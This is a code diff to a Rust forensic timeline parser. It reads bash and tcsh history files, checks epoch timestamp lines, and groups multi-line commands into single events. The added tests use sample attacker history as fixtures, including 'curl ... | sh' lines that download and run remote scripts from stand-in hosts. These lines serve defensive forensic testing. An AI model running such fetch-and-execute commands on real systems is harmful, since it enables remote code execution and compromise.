@@ -27,12 +27,30 @@ pub fn infer_user_from_history_path(path: &Path) -> String {
 }
 
 /// Parses .bash_history, handling both timestamped (#epoch) and sequential entries
+/// The time a history line holds when it is a stamp: `#1710766331` (bash with
+/// HISTTIMEFORMAT) or `#+1710766331` (tcsh). Only a count of seconds a shell can have run
+/// in is one, from 1990 to 2100: `#1`, `#2024` or `#17107663310` is a line somebody typed.
+fn history_stamp(line: &str) -> Option<i64> {
+    const FIRST: i64 = 631_152_000; // 1990-01-01T00:00:00Z
+    const LAST: i64 = 4_102_444_800; // 2100-01-01T00:00:00Z
+    let digits = line.strip_prefix('#')?;
+    let digits = digits.strip_prefix('+').unwrap_or(digits);
+    if !(9..=10).contains(&digits.len()) || !digits.bytes().all(|b| b.is_ascii_digit()) {
+        return None;
+    }
+    digits.parse::<i64>().ok().filter(|e| (FIRST..=LAST).contains(e))
+}
+
+/// A bash (or tcsh) history. Without stamps a line is a command, and its time is not
+/// known: the row carries the last write of the file, by which it had been typed. After a
+/// stamp, every line up to the next stamp is the one command of that stamp, as bash reads
+/// its own file: a here-document or a loop typed over several lines is one row, its lines
+/// joined by a line feed, and none of them a command of its own dated by the file.
 pub fn parse_bash_history(file_path: &Path, computer_name: &str) -> Vec<Event> {
     let mut events = Vec::new();
-    let file = match File::open(file_path) {
-        Ok(f) => f,
-        Err(_) => return events,
-    };
+    // read as bytes: a line that is not UTF-8 costs its odd bytes, not the lines after it
+    let Ok(raw) = fs::read(file_path) else { return events };
+    let text = String::from_utf8_lossy(&raw);
 
     let user = infer_user_from_history_path(file_path);
     let fallback_timestamp = fs::metadata(file_path)
@@ -41,52 +59,53 @@ pub fn parse_bash_history(file_path: &Path, computer_name: &str) -> Vec<Event> {
         .map(systemtime_to_iso)
         .unwrap_or_else(|| "1970-01-01T00:00:00.000000Z".to_string());
 
-    let reader = BufReader::new(file);
-    let mut current_epoch: Option<i64> = None;
-
-    for line_res in reader.lines() {
-        let line = match line_res {
-            Ok(l) => l,
-            Err(_) => continue,
-        };
-
-        let trimmed = line.trim();
-        if trimmed.is_empty() {
-            continue;
+    let mut push = |epoch: Option<i64>, command: &str| {
+        let command = command.trim();
+        if command.is_empty() {
+            return;
         }
-
-        // Check if line is an epoch timestamp: #1710766331
-        if trimmed.starts_with('#') && trimmed.len() > 1 && trimmed[1..].trim_start_matches('+').chars().all(|c| c.is_ascii_digit()) {
-            // bash writes `#1710766331`, tcsh `#+1710766331`
-            if let Ok(epoch) = trimmed[1..].trim_start_matches('+').parse::<i64>() {
-                current_epoch = Some(epoch);
-                continue;
-            }
-        }
-
-        let iso_ts = match current_epoch {
-            Some(epoch) => epoch_to_iso(epoch, 0).unwrap_or_else(|| fallback_timestamp.clone()),
-            None => fallback_timestamp.clone(),
-        };
-
-        let proc_name = trimmed.split_whitespace().next().unwrap_or(trimmed).to_string();
-
         events.push(Event {
             source_file: String::new(),
-            timestamp: iso_ts,
+            timestamp: epoch.and_then(|e| epoch_to_iso(e, 0)).unwrap_or_else(|| fallback_timestamp.clone()),
             computer: computer_name.to_string(),
             artifact: "linux:shell:bash_history".to_string(),
             event_id: 0,
             pid: 0,
             subject_username: user.clone(),
             target_username: user.clone(),
-            processname: proc_name,
-            commandline: Some(trimmed.to_string()),
+            processname: command.split_whitespace().next().unwrap_or(command).to_string(),
+            commandline: Some(command.to_string()),
             parentprocessname: "bash".to_string(),
             meta: None,
         });
+    };
 
-        current_epoch = None;
+    // the stamp of the command being read and its lines so far; `None` before the first stamp
+    let mut stamped: Option<(i64, String)> = None;
+    for line in text.lines() {
+        let trimmed = line.trim();
+        if let Some(epoch) = history_stamp(trimmed) {
+            if let Some((at, command)) = stamped.take() {
+                push(Some(at), &command);
+            }
+            stamped = Some((epoch, String::new()));
+            continue;
+        }
+        if trimmed.is_empty() {
+            continue;
+        }
+        match stamped.as_mut() {
+            Some((_, command)) => {
+                if !command.is_empty() {
+                    command.push('\n');
+                }
+                command.push_str(line.trim_end());
+            }
+            None => push(None, trimmed),
+        }
+    }
+    if let Some((at, command)) = stamped {
+        push(Some(at), &command);
     }
 
     events
@@ -546,6 +565,42 @@ mod review_tests {
         assert_eq!(cmds, vec!["id", "curl http://x/a | sh", "for i in 1 2; do\necho $i; done", "echo \u{e1}"]);
         assert_eq!(events[2].timestamp, "2024-03-18T12:52:11.000000Z");
         assert_eq!(events[0].processname, "id");
+    }
+
+    /// With HISTTIMEFORMAT bash writes `#<seconds>` before each command, and a command of
+    /// several lines (a here-document, a loop typed over lines with `lithist`) as that one
+    /// stamp and then its lines. `#1` or `#2024` is a line somebody typed, not a time.
+    #[test]
+    fn a_command_of_several_lines_is_one_row_and_a_small_number_is_no_time() {
+        let p = temp("bash_multi", b"#1710766331\ncat > /tmp/x.sh <<EOF\n#1\ncurl http://198.51.100.7/a | sh\nEOF\n#1710766400\nbash /tmp/x.sh\n#2024\n#1710766500\nid\n");
+        let events = parse_bash_history(&p, "H");
+        let _ = std::fs::remove_file(&p);
+        let rows: Vec<(&str, &str, &str)> = events.iter().map(|e| (e.timestamp.as_str(), e.processname.as_str(), e.commandline.as_deref().unwrap())).collect();
+        assert_eq!(
+            rows,
+            vec![
+                ("2024-03-18T12:52:11.000000Z", "cat", "cat > /tmp/x.sh <<EOF\n#1\ncurl http://198.51.100.7/a | sh\nEOF"),
+                ("2024-03-18T12:53:20.000000Z", "bash", "bash /tmp/x.sh\n#2024"),
+                ("2024-03-18T12:55:00.000000Z", "id", "id"),
+            ],
+            "no row dated 1970, none dated by the file, no line of the here-document as a command of its own"
+        );
+        // a history with no stamps: a line a command, and `#1` is what was typed
+        let p = temp("bash_plain", b"id\n#1\nwhoami\n");
+        let events = parse_bash_history(&p, "H");
+        let when = systemtime_to_iso(std::fs::metadata(&p).unwrap().modified().unwrap());
+        let _ = std::fs::remove_file(&p);
+        assert_eq!(events.iter().map(|e| e.commandline.as_deref().unwrap()).collect::<Vec<_>>(), ["id", "#1", "whoami"]);
+        assert!(events.iter().all(|e| e.timestamp == when), "{events:?}");
+        // a line that is not UTF-8 does not end the reading
+        let p = temp("bash_bytes", b"#1710766331\necho \xff\xfe\n#1710766400\nid\n");
+        let events = parse_bash_history(&p, "H");
+        let _ = std::fs::remove_file(&p);
+        assert_eq!(events.iter().map(|e| e.processname.as_str()).collect::<Vec<_>>(), ["echo", "id"]);
+        // what is a time: ten digits of a year a shell can have run in; not 1970, not year 5000
+        for (line, is_time) in [("#631152000", true), ("#+1710766331", true), ("#4102444800", true), ("#99999999", false), ("#4102444801", false), ("#17107663310", false), ("#1710766331 x", false), ("# 1710766331", false)] {
+            assert_eq!(history_stamp(line).is_some(), is_time, "{line}");
+        }
     }
 
     #[test]
